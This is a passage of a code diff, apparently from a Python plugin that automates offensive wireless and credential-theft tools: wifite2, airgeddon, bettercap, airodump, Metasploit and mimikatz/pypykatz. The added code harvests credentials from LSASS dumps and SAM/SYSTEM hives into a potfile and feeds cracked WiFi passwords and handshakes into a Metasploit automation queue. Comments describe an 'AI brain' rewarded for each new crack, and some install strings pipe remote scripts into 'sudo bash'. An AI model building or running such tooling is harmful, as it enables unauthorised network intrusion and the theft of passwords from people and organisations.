+    """Append new `account:secret` lines to mimikatz.potfile; return the total."""
+    try:
+        existing = [
+            line.strip()
+            for line in path.read_text(encoding="utf-8", errors="replace").splitlines()
+            if line.strip()
+        ]
+    except OSError:
+        existing = []
+    have = set(existing)
+    for account, secret in pairs:
+        line = f"{account}:{secret}"
+        if line not in have:
+            have.add(line)
+            existing.append(line)
+    try:
+        path.parent.mkdir(parents=True, exist_ok=True)
+        path.write_text(
+            "\n".join(existing) + ("\n" if existing else ""), encoding="utf-8"
+        )
+    except OSError:
+        logger.debug("Could not write mimikatz potfile %s", path, exc_info=True)
+    return len(existing)
+
+
+def _after_mimikatz(cfg: dict, env: dict) -> dict:
+    """Post-run step: parse the console log into mimikatz.potfile, mark loot seen."""
+    paths = env["paths"]
+    rc = env.get("rc")
+    items = mimikatz_loot_items(cfg, paths)
+    if not items:
+        return {}
+    binary = str(env.get("binary") or "")
+    used = items[:1] if _is_pypykatz(binary) else items
+    log_path = Path(
+        str(env.get("log_path") or (Path(paths["run_dir"]) / "logs" / "mimikatz.log"))
+    )
+    try:
+        text = log_path.read_text(encoding="utf-8", errors="replace")
+    except OSError:
+        text = ""
+    pairs = parse_mimikatz_credentials(text)
+    potfile = Path(paths["mimikatz_potfile"])
+    total = _write_mimikatz_potfile(potfile, pairs)
+    if rc not in (0, None):
+        return {
+            "detail": (
+                f"mimikatz exited {rc}; loot kept for retry — "
+                f"{potfile.name} has {total} credential(s)"
+            )
+        }
+    _mimikatz_mark_seen(paths, [item["key"] for item in used])
+    clone = find_mimikatz_clone(cfg)
+    if _is_pypykatz(binary):
+        label = "pypykatz"
+    elif clone and clone.get("exe") and _same_path(binary, clone.get("exe")):
+        label = "mimikatz clone"
+    else:
+        label = "mimikatz"
+    return {
+        "detail": (
+            f"{label}: {len(pairs)} credential(s) -> {potfile.name} "
+            f"({total} saved, {len(used)} loot item(s) parsed)"
+        )
+    }
+
+
+def _standin_mimikatz(cfg: dict, env: dict) -> dict:
+    paths = env["paths"]
+    loot = mimikatz_loot_dir(cfg, paths)
+    items = mimikatz_loot_items(cfg, paths)
+    potfile = Path(paths["mimikatz_potfile"])
+    saved = 0
+    if potfile.exists():
+        try:
+            saved = sum(
+                1 for line in potfile.read_text(encoding="utf-8", errors="replace").splitlines()
+                if line.strip()
+            )
+        except OSError:
+            saved = 0
+    try:
+        Path(paths["run_dir"]).mkdir(parents=True, exist_ok=True)
+        (Path(paths["run_dir"]) / MIMIKATZ_STANDIN_FILE).write_text(
+            json.dumps({"updated": time.time(), "pending": len(items), "saved": saved}),
+            encoding="utf-8",
+        )
+    except OSError:
+        pass
+    if items:
+        detail = (
+            f"Python stand-in (not mimikatz): {len(items)} loot item(s) waiting in {loot} "
+            f"(install mimikatz or pypykatz) — {saved} credential(s) already in {potfile.name}"
+        )
+    else:
+        detail = (
+            f"Python stand-in (not mimikatz): no new loot — drop an LSASS .dmp or "
+            f"SAM+SYSTEM hives in {loot}; {saved} credential(s) in {potfile.name}"
+        )
+    clone = mimikatz_clone_info(cfg)
+    if clone.get("found"):
+        if clone.get("exe_rel"):
+            if clone.get("wine"):
+                detail += f" — clone {clone['path']} has {clone['exe_rel']} (wine {clone['wine']})"
+            else:
+                detail += f" — clone {clone['path']} has {clone['exe_rel']} but wine is missing"
+        else:
+            detail += f" — clone {clone['path']} is source only (add x64/mimikatz.exe from a release)"
+    return {"detail": detail}
 
 
 # HTTP upload helper (requests when present, stdlib multipart otherwise)
@@ -420,6 +1329,7 @@ def parse_potfile_line(line: str, source: str = "") -> dict | None:
         return {
             "ssid": ssid,
             "passwd": passwd,
+            "key": f"{ssid}|{passwd}",
             "mac": parts[3] if len(parts) > 3 else "",
             "client": parts[4] if len(parts) > 4 else "",
             "pmkid": parts[2] if len(parts) > 2 else "",
@@ -434,6 +1344,7 @@ def parse_potfile_line(line: str, source: str = "") -> dict | None:
         return {
             "ssid": parts[-2],
             "passwd": parts[-1],
+            "key": f"{parts[-2]}|{parts[-1]}",
             "mac": parts[-4],
             "client": parts[-3],
             "source": source,
@@ -443,6 +1354,7 @@ def parse_potfile_line(line: str, source: str = "") -> dict | None:
         return {
             "ssid": parts[1],
             "passwd": parts[2],
+            "key": f"{parts[1]}|{parts[2]}",
             "mac": parts[0],
             "client": "",
             "source": source,
@@ -452,6 +1364,7 @@ def parse_potfile_line(line: str, source: str = "") -> dict | None:
         return {
             "ssid": parts[0],
             "passwd": parts[1],
+            "key": f"{parts[0]}|{parts[1]}",
             "mac": "",
             "client": "",
             "source": source,
@@ -495,6 +1408,119 @@ def parse_potfiles(paths: dict, limit: int = 20) -> list[dict]:
     return cracks
 
 
+# Structured crack/handshake events for the Metasploit automation hook
+
+_PCAP_SOURCE_TOKENS = (
+    ("bettercap", "bettercap"),
+    ("kismet", "kismet"),
+    ("wifite", "wifite2"),
+    ("airgeddon", "airgeddon"),
+    ("airodump", "airodump"),
+    ("marauder", "marauder"),
+    ("metasploit", "metasploit"),
+    ("mimikatz", "mimikatz"),
+)
+
+
+def pcap_source(name: str) -> tuple[str, bool]:
+    """Map a capture file name to (source engine, is_standin)."""
+    stem = Path(name).stem.lower()
+    standin = "standin" in stem
+    for token, engine in _PCAP_SOURCE_TOKENS:
+        if token in stem:
+            return engine, standin
+    base = stem.split("-")[0].split("_")[0]
+    return (base or "capture"), standin
+
+
+def potfile_source(name: str) -> str:
+    """Map a potfile name to the engine that writes it."""
+    low = Path(name).name.lower()
+    if "hashcat" in low:
+        return "hashcat"
+    if "wpa-sec" in low or "wpa_sec" in low:
+        return "wpa_sec"
+    if "onlinehashcrack" in low or "ohc" in low:
+        return "onlinehashcrack"
+    if "wigle" in low:
+        return "wigle"
+    if "mimikatz" in low or "pypykatz" in low:
+        return "mimikatz"
+    if "hcxpcapng" in low or "hcxtools" in low:
+        return "hcxtools"
+    return Path(name).name.split(".")[0] or "potfile"
+
+
+def collect_metasploit_events(paths: dict) -> list[dict]:
+    """Structured crack/handshake events, oldest first, deduplicated by id.
+
+    One event per capture file (id `handshake:<file>`) and one per cracked
+    credential (id `crack:<ssid>|<passwd>`, the same key the AI brain uses).
+    Each event carries the source engine, crack key, the pcap + hcxtools
+    22000 (hccapx) paths and the record timestamp (file mtime), so a separate
+    consumer can act on new captures without importing anything from here.
+    """
+    pmkid = Path(paths["pmkid"])
+    hash_path = str(pmkid) if pmkid.exists() else ""
+    captures = []
+    for path in _capture_files(paths):
+        if path.suffix.lower() in (".pcap", ".pcapng", ".cap"):
+            captures.append(path)
+    captures.sort(key=lambda p: (p.stat().st_mtime if p.exists() else 0.0, p.name))
+    newest_pcap = str(captures[-1]) if captures else ""
+    events: list[dict] = []
+    for path in captures:
+        source, standin = pcap_source(path.name)
+        try:
+            stamp = path.stat().st_mtime
+        except OSError:
+            stamp = 0.0
+        events.append({
+            "id": f"handshake:{path.name}",
+            "kind": "handshake",
+            "source": source,
+            "source_engine": source,
+            "standin": standin,
+            "crack_key": "",
+            "ssid": "",
+            "passwd": "",
+            "pcap": str(path),
+            "hccapx": hash_path,
+            "timestamp": stamp,
+        })
+    for potfile in _potfile_paths(paths):
+        try:
+            lines = potfile.read_text(encoding="utf-8", errors="replace").splitlines()
+            stamp = potfile.stat().st_mtime
+        except OSError:
+            continue
+        source = potfile_source(potfile.name)
+        for raw in lines:
+            parsed = parse_potfile_line(raw, source=potfile.name)
+            if not parsed:
+                continue
+            crack_key = f"{parsed.get('ssid', '')}|{parsed.get('passwd', '')}"
+            events.append({
+                "id": f"crack:{crack_key}",
+                "kind": "crack",
+                "source": source,
+                "source_engine": source,
+                "standin": False,
+                "crack_key": crack_key,
+                "ssid": parsed.get("ssid", ""),
+                "passwd": parsed.get("passwd", ""),
+                "mac": parsed.get("mac", ""),
+                "pcap": newest_pcap,
+                "hccapx": hash_path,
+                "potfile": str(potfile),
+                "timestamp": stamp,
+            })
+    unique: dict[str, dict] = {}
+    for event in events:
+        unique.setdefault(event["id"], event)
+    return sorted(unique.values(), key=lambda e: (float(e.get("timestamp") or 0.0), e["id"]))
+
+
 # Python stand-ins for engines whose native binary is absent
 
 def _standin_sniffer(cfg: dict, env: dict, filename: str) -> dict:
@@ -524,10 +1550,6 @@ def _standin_sniffer(cfg: dict, env: dict, filename: str) -> dict:
 
 def _standin_bettercap(cfg: dict, env: dict) -> dict:
     return _standin_sniffer(cfg, env, "bettercap-standin.pcap")
-
-
-def _standin_hcxdumptool(cfg: dict, env: dict) -> dict:
-    return _standin_sniffer(cfg, env, "hcxdump-standin.pcap")
 
 
 def _standin_hcxtools(cfg: dict, env: dict) -> dict:
@@ -594,7 +1616,7 @@ def _standin_gps(cfg: dict, env: dict) -> dict:
     return {"detail": f"Python GPS reader: {stats['error'] or 'waiting for fix'}"}
 
 
-def _make_scan_standin(name: str):
+def _make_scan_standin(name: str, label: str = "Python scan"):
     def handler(cfg: dict, env: dict) -> dict:
         store = env["store"]
         scanner = store.get(name)
@@ -609,8 +1631,8 @@ def _make_scan_standin(name: str):
             store[name] = scanner
         stats = scanner.stats()
         if stats["count"]:
-            return {"detail": f"Python scan ({stats['source']}): {stats['count']} SSID(s) seen"}
-        return {"detail": f"Python scan: {stats['error'] or 'starting'}"}
+            return {"detail": f"{label} ({stats['source']}): {stats['count']} SSID(s) seen"}
+        return {"detail": f"{label}: {stats['error'] or 'starting'}"}
     return handler
 
 
@@ -622,6 +1644,11 @@ class _SerialWriter:
         self.command = command
         self.sent = False
         self.error = ""
+        if os.name == "nt" and (not port or port.startswith("/dev/")):
+            # C:\dev\ttyUSB0 would be a regular file on Windows, not a serial
+            # port: wait for a real COM port (plug the Marauder board in).
+            self.error = f"{port or 'no port'} is not a Windows serial port; use a COM port (plug in the ESP32 Marauder)"
+            return
         try:
             with open(port, "ab", buffering=0) as handle:
                 handle.write((command.strip() + "\n").encode("ascii", "ignore"))
@@ -639,7 +1666,7 @@ class _SerialWriter:
 def _standin_marauder(cfg: dict, env: dict) -> dict:
     store = env["store"]
     name = env["name"]
-    port = str(cfg.get("port") or "/dev/ttyUSB0")
+    port = marauder_port(cfg)
     command = str(cfg.get("command") or "scanall")
     writer = store.get(name)
     if writer is None:
@@ -669,6 +1696,10 @@ class EngineSpec:
     hardware_only: bool = False
     needs_iface: bool = False
     fix_cmd: str = ""
+    extra_dirs: tuple[str, ...] = ()
+    after: Callable[[dict, dict], dict] | None = None  # periodic post-run step
+    waiting_hint: str = ""  # last_result shown when build() has no input yet
+    discover: Callable[[dict], str | None] | None = None  # extra binary lookup before PATH
 
 
 ENGINES: tuple[EngineSpec, ...] = (
@@ -680,13 +1711,6 @@ ENGINES: tuple[EngineSpec, ...] = (
         fix_cmd="sudo apt-get install -y bettercap",
     ),
     EngineSpec(
-        "hcxdumptool", "PMKID + handshake dumper",
-        ("hcxdumptool",), "daemon",
-        install="apt install hcxdumptool", build=build_hcxdumptool, needs_iface=True,
-        standin=_standin_hcxdumptool, standin_interval=10.0,
-        fix_cmd="sudo apt-get install -y hcxdumptool",
-    ),
-    EngineSpec(
         "kismet", "Passive sniffer + GPS wardriving",
         ("kismet",), "daemon",
         install="apt install kismet", build=build_kismet, needs_iface=True,
@@ -694,11 +1718,18 @@ ENGINES: tuple[EngineSpec, ...] = (
         fix_cmd="sudo apt-get install -y kismet",
     ),
     EngineSpec(
-        "wifite", "Automated Wifite2 attack loop",
+        "wifite2", "Wifite2 automated attack loop (WPS / WPA / WPA3 / WEP)",
         ("wifite", "wifite2"), "daemon",
-        install="pip install wifite or git clone wifite2", build=build_wifite, needs_iface=True,
-        standin=_make_scan_standin("wifite"), standin_interval=15.0,
-        fix_cmd="sudo apt-get install -y wifite || git clone https://github.com/derv82/wifite2 /opt/wifite2",
+        install="apt install wifite (wifite2) or git clone https://github.com/kimocoder/wifite2",
+        build=build_wifite2, needs_iface=True,
+        standin=_make_scan_standin("wifite2"), standin_interval=15.0,
+        fix_cmd=(
+            "sudo apt-get install -y wifite || (sudo git clone --depth 1 "
+            "https://github.com/kimocoder/wifite2 /opt/wifite2 && printf "
+            "'#!/bin/sh\\nexec python3 /opt/wifite2/wifite.py \"$@\"\\n' | "
+            "sudo tee /usr/local/bin/wifite2 >/dev/null && "
+            "sudo chmod +x /usr/local/bin/wifite2)"
+        ),
     ),
     EngineSpec(
         "airgeddon", "Airgeddon attack menu engine",
@@ -706,6 +1737,37 @@ ENGINES: tuple[EngineSpec, ...] = (
         install="git clone https://github.com/v1s1t0r1sh3r3/airgeddon", build=build_airgeddon, needs_iface=True,
         standin=_make_scan_standin("airgeddon"), standin_interval=15.0,
         fix_cmd="git clone https://github.com/v1s1t0r1sh3r3/airgeddon /opt/airgeddon && sudo ln -sf /opt/airgeddon/airgeddon.sh /usr/local/bin/airgeddon",
+    ),
+    EngineSpec(
+        "airodump", "airodump-ng rolling capture + channel scan",
+        ("airodump-ng",), "daemon",
+        install="apt install aircrack-ng", build=build_airodump, needs_iface=True,
+        standin=_make_scan_standin("airodump"), standin_interval=15.0,
+        fix_cmd="sudo apt-get install -y aircrack-ng",
+    ),
+    EngineSpec(
+        "metasploit", "Metasploit Framework console (exploit + WiFi toolkit)",
+        ("msfconsole",), "daemon",
+        install="curl https://raw.githubusercontent.com/rapid7/metasploit-omnibus/master/config/templates/metasploit-framework-wrappers/msfupdate.erb > /tmp/msfinstall && chmod 755 /tmp/msfinstall && sudo /tmp/msfinstall",
+        build=build_metasploit,
+        standin=_make_scan_standin("metasploit", "Python scan stand-in (not msfconsole)"),
+        standin_interval=15.0, extra_dirs=METASPLOIT_EXTRA_DIRS,
+        fix_cmd="curl -sSL https://raw.githubusercontent.com/rapid7/metasploit-omnibus/master/config/templates/metasploit-framework-wrappers/msfupdate.erb | sudo bash (or sudo apt-get install -y metasploit-framework)",
+    ),
+    EngineSpec(
+        "mimikatz", "Windows credential dumper (LSASS dump + SAM/SYSTEM hives)",
+        ("mimikatz", "mimikatz.exe", "pypykatz"), "periodic", interval=120.0,
+        install=(
+            "apt-get install mimikatz (Kali) or Wine + mimikatz.exe from "
+            "https://github.com/gentilkiwi/mimikatz/releases (Linux: pip install pypykatz)"
+        ),
+        build=build_mimikatz, after=_after_mimikatz, discover=mimikatz_clone_binary,
+        standin=_standin_mimikatz, standin_interval=30.0,
+        waiting_hint="waiting for loot: drop an LSASS .dmp or SAM+SYSTEM hives in captures/loot",
+        fix_cmd=(
+            "sudo apt-get install -y mimikatz || python3 -m pip install --user "
+            "--break-system-packages pypykatz"
+        ),
     ),
     EngineSpec(
         "marauder", "ESP32 Marauder over USB serial / Flipper",
@@ -791,8 +1853,12 @@ class CaptureEngineSupervisor:
         clock: Callable[[], float] | None = None,
         heal_runner: Callable[[list[str]], Any] | None = None,
         iface_dir: Path | str | None = None,
+        serial_probe: Callable[[], list[str]] | None = None,
     ) -> None:
         self.config = dict(config or {})
+        # Serial devices for hardware-only engines (marauder): pyserial / the
+        # Windows SERIALCOMM key / /dev/ttyUSB* / /dev/ttyACM*; injectable.
+        self._serial_probe = serial_probe or serial_ports
         # None = do not test interface presence (bare supervisor / non-Linux);
         # CaptureEnginesPlugin passes /sys/class/net on Linux so real runs flag a missing wlan.
         self._iface_dir: Path | None = Path(iface_dir) if iface_dir is not None else None
@@ -817,6 +1883,12 @@ class CaptureEngineSupervisor:
         self._heal_runner = heal_runner
         self._heal_thread: threading.Thread | None = None
         self._heal_report: dict = {"ran": False, "detail": "not started", "fixed": []}
+        # Structured crack/handshake events for the msf automation consumer.
+        self._msf_events: list[dict] = []
+        self._msf_event_ids: set = set()
+        self._msf_signature: tuple | None = None
+        # mimikatz /opt/loki clone discovery (1 s cache for the published state).
+        self._clone_cache: dict = {"at": 0.0, "key": None, "value": None}
 
     @staticmethod
     def _blank(spec: EngineSpec) -> dict:
@@ -839,6 +1911,8 @@ class CaptureEngineSupervisor:
             "install": spec.install,
             "fix_cmd": spec.fix_cmd,
             "standin": False,
+            "standin_label": "",
+            "retry_count": 0,
             "hardware_only": bool(spec.hardware_only),
         }
 
@@ -849,6 +1923,29 @@ class CaptureEngineSupervisor:
             if isinstance(section, dict):
                 return section
         return {}
+
+    def _mimikatz_clone(self) -> dict:
+        """Clone discovery for the mimikatz row (1 s cache for published state)."""
+        cfg = self._engine_cfg("mimikatz")
+        try:
+            key = tuple(str(path) for path, _source in mimikatz_clone_roots(cfg))
+        except Exception:
+            key = ()
+        now = time.monotonic()
+        cache = self._clone_cache
+        if (
+            cache.get("key") == key
+            and cache.get("value") is not None
+            and (now - float(cache.get("at") or 0.0)) < 1.0
+        ):
+            return dict(cache["value"])
+        try:
+            value = mimikatz_clone_info(cfg)
+        except Exception:
+            logger.debug("mimikatz clone discovery failed", exc_info=True)
+            value = {"found": False}
+        self._clone_cache = {"at": now, "key": key, "value": value}
+        return dict(value)
 
     def _env(self, spec: EngineSpec, cfg: dict, binary: str) -> dict:
         return {
@@ -867,10 +1964,24 @@ class CaptureEngineSupervisor:
         explicit = cfg.get("bin")
         if explicit:
             return str(explicit)
+        if spec.discover is not None:
+            try:
+                found = spec.discover(cfg)
+            except Exception:
+                logger.debug("Binary discovery for %s failed", spec.name, exc_info=True)
+                found = None
+            if found:
+                return str(found)
         for candidate in spec.binaries:
             found = self._which(candidate)
             if found:
                 return found
+        # Late installs that are not on PATH yet (e.g. /opt/metasploit-framework/bin).
+        for directory in spec.extra_dirs:
+            for candidate in spec.binaries:
+                path = Path(directory) / candidate
+                if path.exists():
+                    return str(path)
         return None
 
     def _auto_start(self, spec: EngineSpec, cfg: dict) -> bool:
@@ -894,13 +2005,10 @@ class CaptureEngineSupervisor:
         port = str(cfg.get("port") or "/dev/ttyUSB0")
         if port and Path(port).exists():
             return True
-        if os.name == "posix":
-            return bool(glob.glob("/dev/ttyUSB*") or glob.glob("/dev/ttyACM*"))
         try:
-            from serial.tools import list_ports  # type: ignore
-            return bool(list(list_ports.comports()))
+            return bool(self._serial_probe())
         except Exception:
-            return bool(glob.glob("COM*"))
+            return False
 
     # lifecycle
 
@@ -908,9 +2016,15 @@ class CaptureEngineSupervisor:
         now = self._clock() if now is None else now
         self._started = True
         missing_binaries: list[str] = []
+        try:
+            # bettercap, airodump and kismet write their captures here; create it before launch.
+            self.paths["handshakes"].mkdir(parents=True, exist_ok=True)
+        except OSError:
+            logger.debug("Could not create handshakes dir %s", self.paths["handshakes"], exc_info=True)
         with self._lock:
             for spec in self.specs:
                 st = self._status[spec.name]
+                st["retry_count"] = 0
                 cfg = self._engine_cfg(spec.name)
                 if not self.config.get("enabled", True) or cfg.get("enabled") is False:
                     st["status"] = "disabled"
@@ -966,6 +2080,26 @@ class CaptureEngineSupervisor:
             return float(cfg.get("retry_interval", self.config.get("retry_interval", 15.0)))
         except (TypeError, ValueError):
             return 15.0
+
+    def _standin_backoff(self, spec: EngineSpec, cfg: dict, attempt: int) -> float:
+        """Exponential backoff for re-probing an absent binary (capped, never stops)."""
+        try:
+            base = float(cfg.get("standin_interval", spec.standin_interval))
+        except (TypeError, ValueError):
+            base = float(spec.standin_interval or 15.0)
+        try:
+            factor = float(cfg.get("retry_backoff", self.config.get("retry_backoff", 2.0)))
+        except (TypeError, ValueError):
+            factor = 2.0
+        try:
+            cap = float(cfg.get("retry_max_interval", self.config.get("retry_max_interval", 300.0)))
+        except (TypeError, ValueError):
+            cap = 300.0
+        try:
+            delay = base * (factor ** min(max(int(attempt), 0), 8))
+        except OverflowError:
+            delay = cap
+        return max(1.0, min(cap, delay))
 
     def tick(self, now: float | None = None) -> None:
         now = self._clock() if now is None else now
@@ -1071,6 +2205,8 @@ class CaptureEngineSupervisor:
         st = self._status[spec.name]
         self._stop_standin(spec.name)
         st["standin"] = False
+        st["standin_label"] = ""
+        st["retry_count"] = 0
         env = self._env(spec, cfg, binary)
         try:
             cmd = spec.build(cfg, env) if spec.build is not None else None
@@ -1080,7 +2216,7 @@ class CaptureEngineSupervisor:
             return False
         if not cmd:
             st["status"] = "waiting"
-            st["last_result"] = f"waiting for capture input ({spec.name})"
+            st["last_result"] = spec.waiting_hint or f"waiting for capture input ({spec.name})"
             st["command"] = []
             return False
 
@@ -1090,13 +2226,19 @@ class CaptureEngineSupervisor:
             log_path.parent.mkdir(parents=True, exist_ok=True)
             self.paths["handshakes"].mkdir(parents=True, exist_ok=True)
             log_handle = open(log_path, "ab", buffering=0)
-            proc = self._proc_factory(
-                cmd,
-                stdin=subprocess.DEVNULL,
-                stdout=log_handle,
-                stderr=subprocess.STDOUT,
-                cwd=str(self.run_dir),
-            )
+            command = spawn_command(cmd)
+            popen_kwargs: dict[str, Any] = {
+                "stdin": subprocess.DEVNULL,
+                "stdout": log_handle,
+                "stderr": subprocess.STDOUT,
+                "cwd": str(self.run_dir),
+            }
+            env = spawn_env(command)
+            if env is not None:
+                # omnibus msfconsole launched as ruby.exe directly: replicate
+                # the .bat wrapper's cleared GEM_*/RUBY_* and embedded bin PATH.
+                popen_kwargs["env"] = env
+            proc = self._proc_factory(command, **popen_kwargs)
         except Exception as exc:
             if log_handle is not None:
                 try:
@@ -1123,14 +2265,38 @@ class CaptureEngineSupervisor:
         st["pid"] = None
         st["last_exit"] = rc
         if spec.mode == "daemon":
-            if rc not in (0, None):
+            clean_exit = rc in (0, None)
+            # A clean exit only counts as a planned recycle when the process
+            # actually stayed up (msfconsole ran out its bounded keepalive
+            # sleep).  An instant rc=0 - an eval ending in `exit`, a broken
+            # install - counts against the crash budget instead, so the
+            # supervisor backs off rather than relaunching in a hot loop.
+            try:
+                min_uptime = float(cfg.get("clean_exit_min_uptime",
+                                           self.config.get("clean_exit_min_uptime", 5.0)))
+            except (TypeError, ValueError):
+                min_uptime = 5.0
+            last_run = st.get("last_run")
+            uptime = (now - float(last_run)) if last_run is not None else None
+            planned = bool(clean_exit and (uptime is None or uptime >= max(0.0, min_uptime)))
+            if not clean_exit:
                 st["last_error"] = f"exit code {rc}"
+            elif not planned:
+                st["last_error"] = f"quick exit ({uptime:.1f}s uptime, rc 0)"
             allow_restart = bool(cfg.get("restart", self.config.get("restart", True)))
             max_restarts = int(cfg.get("max_restarts", self.config.get("max_restarts", 5)))
-            if allow_restart and st["restarts"] < max_restarts and self._auto_start(spec, cfg):
-                backoff = float(cfg.get("restart_backoff", self.config.get("restart_backoff", 5)))
-                delay = backoff * (st["restarts"] + 1)
-                st["restarts"] = int(st["restarts"]) + 1
+            backoff = float(cfg.get("restart_backoff", self.config.get("restart_backoff", 5)))
+            if allow_restart and self._auto_start(spec, cfg) and (
+                planned or st["restarts"] < max_restarts
+            ):
+                if planned:
+                    # Planned recycle (e.g. msfconsole's bounded keepalive sleep
+                    # ran out): relaunch without spending the crash-restart budget.
+                    st["restarts"] = 0
+                    delay = backoff
+                else:
+                    delay = backoff * (st["restarts"] + 1)
+                    st["restarts"] = int(st["restarts"]) + 1
                 st["status"] = "restarting"
                 st["next_run"] = now + delay
             elif spec.standin is not None and self._auto_start(spec, cfg):
@@ -1146,6 +2312,18 @@ class CaptureEngineSupervisor:
         st["status"] = "idle"
         if rc not in (0, None):
             st["last_error"] = f"exit code {rc}"
+        if spec.after is not None:
+            env = self._env(spec, cfg, st.get("binary") or "")
+            env["rc"] = rc
+            env["log_path"] = str(self.run_dir / "logs" / f"{spec.name}.log")
+            try:
+                note = spec.after(cfg, env) or {}
+            except Exception as exc:
+                logger.exception("Post-run step %s failed", spec.name)
+                note = {"detail": f"post-run step failed: {type(exc).__name__}: {exc}"}
+            detail = str(note.get("detail") or "") if isinstance(note, dict) else ""
+            if detail:
+                st["last_result"] = detail
         interval = float(cfg.get("interval", spec.interval or 60))
         st["next_run"] = now + interval if interval > 0 else None
 
@@ -1160,8 +2338,11 @@ class CaptureEngineSupervisor:
             st["last_error"] = detail
         st["status"] = "degraded"
         st["standin"] = True
+        st["standin_label"] = f"STAND-IN ({spec.name} native not running)"
         st["last_result"] = detail or f"Python stand-in active for {spec.name}"
-        st["next_run"] = now + float(cfg.get("standin_interval", spec.standin_interval))
+        attempt = int(st.get("retry_count", 0) or 0)
+        st["retry_count"] = attempt + 1
+        st["next_run"] = now + self._standin_backoff(spec, cfg, attempt)
 
     def _stop_standin(self, name: str) -> None:
         obj = self._standin_objects.pop(name, None)
@@ -1244,7 +2425,7 @@ class CaptureEngineSupervisor:
     def _default_heal(self, missing_names: list[str]) -> dict:
         details: list[str] = []
         ran = False
-        pip_fallbacks = {"wifite": ["wifite"]}
+        pip_fallbacks = {"wifite2": ["wifite"]}
         for name in missing_names:
             for package in pip_fallbacks.get(name, ()):
                 pip = [sys.executable, "-m", "pip", "install", "--user", "--quiet", package]
@@ -1296,6 +2477,13 @@ class CaptureEngineSupervisor:
         view["kind"] = kind
         view["state"] = STATE_LABELS.get(status, "RUN")
         view["state_short"] = view["state"]
+        standin = bool(st.get("standin"))
+        view["standin"] = standin
+        # True only when a real native binary is behind the row (never a stand-in).
+        view["live"] = status == "running" and not standin
+        view["standin_label"] = str(
+            st.get("standin_label") or ("STAND-IN — Python fallback, not the real binary" if standin else "")
+        )
         fix_cmd = spec.fix_cmd
         if status == "running":
             reason = detail or f"running {Path(str(st.get('binary') or spec.name)).name} on {self.iface}"
@@ -1308,8 +2496,11 @@ class CaptureEngineSupervisor:
                 fix = "none — running"
         elif status == "degraded":
             reason = detail or f"Python stand-in active for {spec.name}"
-            if not reason.startswith("Python") and "after native" not in reason and "fallback" not in reason:
-                reason = "Python stand-in: " + reason
+            if not reason.upper().startswith("STAND-IN"):
+                if reason.startswith("Python") or "fallback" in reason or "after native" in reason:
+                    reason = f"STAND-IN — {reason}"
+                else:
+                    reason = f"STAND-IN — Python stand-in: {reason}"
             fix = f"install the native binary: {fix_cmd}" if fix_cmd else "none — Python stand-in running"
             if st.get("iface_missing"):
                 missing = st["iface_missing"]
@@ -1317,10 +2508,13 @@ class CaptureEngineSupervisor:
                 fix = f"attach the monitor-mode adapter for {missing} or set [plugins.capture_engines] iface to an existing interface"
                 fix_cmd = "ls /sys/class/net"
         elif status == "restarting":
-            err = str(st.get("last_error") or "exited").strip()
             attempt = int(st.get("restarts", 0) or 0)
             limit = int(cfg.get("max_restarts", self.config.get("max_restarts", 5)) or 5)
-            reason = f"restarting after {err} (attempt {attempt}/{limit}); falls back to the Python stand-in after the last try"
+            if st.get("last_error"):
+                err = str(st.get("last_error")).strip()
+                reason = f"restarting after {err} (attempt {attempt}/{limit}); falls back to the Python stand-in after the last try"
+            else:
+                reason = "recycling after clean exit (bounded keepalive sleep); relaunching automatically"
             fix = "auto-restart in progress — nothing to do unless it keeps failing"
         elif status == "hardware":
             port = str(cfg.get("port") or "/dev/ttyUSB0")
@@ -1350,9 +2544,77 @@ class CaptureEngineSupervisor:
         view["bucket"] = view["state"]
         return view
 
+    # structured crack/handshake events for the msf automation consumer
+
+    def _metasploit_signature(self) -> tuple:
+        items = []
+        watched = (
+            list(_capture_files(self.paths))
+            + list(_potfile_paths(self.paths))
+            + [Path(self.paths["pmkid"])]
+        )
+        for path in watched:
+            try:
+                stat = path.stat()
+            except OSError:
+                continue
+            items.append((str(path), stat.st_mtime_ns, stat.st_size))
+        return tuple(sorted(items))
+
+    def _refresh_metasploit_queue(self) -> list[dict]:
+        """Merge newly recorded cracks/handshakes into the msf event queue.
+
+        Re-scans only when a capture/potfile stat changed, so a tick is one
+        glob+stat; events are deduplicated by id (crack key / pcap file name)
+        so a repeated scan or a supervisor restart never doubles an event.
+        The same list is published in the snapshot and written to
+        handshakes/metasploit_queue.json for a separate consumer module.
+        """
+        queue_path = Path(self.paths["handshakes"]) / METASPLOIT_QUEUE_FILE
+        signature = self._metasploit_signature()
+        if signature == self._msf_signature and (not self._msf_events or queue_path.exists()):
+            return [dict(event) for event in self._msf_events[-METASPLOIT_QUEUE_LIMIT:]]
+        self._msf_signature = signature
+        try:
+            fresh = collect_metasploit_events(self.paths)
+        except Exception:
+            logger.debug("metasploit queue scan failed", exc_info=True)
+            fresh = []
+        added = False
+        for event in fresh:
+            event_id = str(event.get("id") or "")
+            if not event_id or event_id in self._msf_event_ids:
+                continue
+            self._msf_event_ids.add(event_id)
+            self._msf_events.append(event)
+            added = True
+        hash_path = str(self.paths["pmkid"]) if Path(self.paths["pmkid"]).exists() else ""
+        if hash_path:
+            for event in self._msf_events:
+                if not event.get("hccapx"):
+                    event["hccapx"] = hash_path
+        if len(self._msf_events) > METASPLOIT_QUEUE_LIMIT:
+            self._msf_events = self._msf_events[-METASPLOIT_QUEUE_LIMIT:]
+        if added or not queue_path.exists():
+            self._write_metasploit_queue(queue_path)
+        return [dict(event) for event in self._msf_events]
+
+    def _write_metasploit_queue(self, queue_path: Path) -> None:
+        try:
+            queue_path.parent.mkdir(parents=True, exist_ok=True)
+            payload = {
+                "updated": time.time(),
+                "count": len(self._msf_events),
+                "events": self._msf_events,
+            }
+            queue_path.write_text(json.dumps(payload, indent=2), encoding="utf-8")
+        except OSError:
+            logger.debug("Could not write metasploit queue %s", queue_path, exc_info=True)
+
     @property
     def state(self) -> dict:
         with self._lock:
+            queue = self._refresh_metasploit_queue()
             engines = {}
             for name, st in self._status.items():
                 spec = self._specs_by_name.get(name)
@@ -1375,13 +2637,37 @@ class CaptureEngineSupervisor:
             summary["missing"] = 0
             summary["unconfigured"] = 0
             summary["active"] = summary["total"] - summary["disabled"]
+            cracks = self.cracks(limit=8)
+            # Same crack list under summary.cracks: the AI brain keys on
+            # crack["key"] ("ssid|passwd") to pay out only for new cracks.
+            summary["cracks"] = cracks
+            summary["crack_count"] = len(cracks)
             heal_pending = bool(self._heal_thread is not None and self._heal_thread.is_alive())
+            mim_cfg = self._engine_cfg("mimikatz")
+            clone_info = self._mimikatz_clone() if "mimikatz" in engines else {"found": False}
+            mim_view = engines.get("mimikatz")
+            if isinstance(mim_view, dict):
